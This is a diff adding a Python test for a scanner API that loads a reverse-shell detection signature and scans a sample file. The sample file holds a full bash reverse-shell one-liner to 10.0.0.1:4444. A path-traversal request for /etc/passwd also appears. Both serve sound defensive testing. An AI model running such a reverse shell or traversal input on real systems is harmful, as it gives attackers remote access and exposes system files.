@@ -177,6 +177,70 @@ class TestAPI(unittest.TestCase):
             srv.ServeHTTP(rec_trav, newTestRequest("GET", "/../etc/passwd"))
             self.assertEqual(rec_trav.Code, 404)
 
+    def test_scan_sse_cancel_and_db_update(self) -> None:
+        from cmd.heavn.main import dbStatusAdapter
+        from internal.db import db as db_mod
+
+        with tempfile.TemporaryDirectory() as tmp_dir:
+            store = db_mod.Open(os.path.join(tmp_dir, "heavn.db"))
+            try:
+                manifest_file = os.path.join(tmp_dir, "manifest.json")
+                with open(manifest_file, "w", encoding="utf-8") as fh:
+                    json.dump(
+                        {
+                            "version": "2026.12.28-1",
+                            "publishedAt": "2026-12-28T09:00:00Z",
+                            "signatures": [
+                                {
+                                    "id": "SIG-PAT-1",
+                                    "name": "Test.RevShell",
+                                    "type": "pattern",
+                                    "value": r"/dev/tcp/[0-9.]+/[0-9]+",
+                                    "severity": "high",
+                                    "active": True,
+                                }
+                            ],
+                        },
+                        fh,
+                    )
+
+                scan_dir = os.path.join(tmp_dir, "samples")
+                os.mkdir(scan_dir)
+                with open(os.path.join(scan_dir, "bad.sh"), "w", encoding="utf-8") as fh:
+                    fh.write("bash -i >& /dev/tcp/10.0.0.1/4444 0>&1\n")
+
+                srv = NewServer(dbStatusAdapter(store), SandboxStatus(), manifest_path=manifest_file)
+
+                rec_upd = ResponseRecorder()
+                req_upd = newTestRequest("POST", "/api/v1/db/update")
+                srv.ServeHTTP(rec_upd, req_upd)
+                self.assertEqual(rec_upd.Code, 200)
+                upd_body = _decodeJSONObject(rec_upd.Body)
+                self.assertEqual(upd_body["currentVersion"], "2026.12.28-1")
+                self.assertEqual(upd_body["totalSignatures"], 1)
+
+                rec_scan = ResponseRecorder()
+                req_scan = newTestRequest("POST", "/api/v1/scan")
+                req_scan.body = json.dumps({"targetPath": scan_dir}).encode("utf-8")
+                srv.ServeHTTP(rec_scan, req_scan)
+                self.assertEqual(rec_scan.Code, 202)
+                scan_id = str(_decodeJSONObject(rec_scan.Body)["scanId"])
+
+                rec_stream = ResponseRecorder()
+                srv.ServeHTTP(rec_stream, newTestRequest("GET", f"/api/v1/scan/{scan_id}/stream"))
+                self.assertEqual(rec_stream.Code, 200)
+                self.assertIn("text/event-stream", rec_stream.Headers.get("Content-Type", ""))
+                stream_text = rec_stream.Body.decode("utf-8")
+                self.assertIn("event: progress", stream_text)
+                self.assertIn("event: completed", stream_text)
+                self.assertIn("Test.RevShell", stream_text)
+
+                rec_cancel = ResponseRecorder()
+                srv.ServeHTTP(rec_cancel, newTestRequest("POST", f"/api/v1/scan/{scan_id}/cancel"))
+                self.assertEqual(rec_cancel.Code, 200)
+            finally:
+                store.Close()
+
 
 if __name__ == "__main__":
     _ = unittest.main()
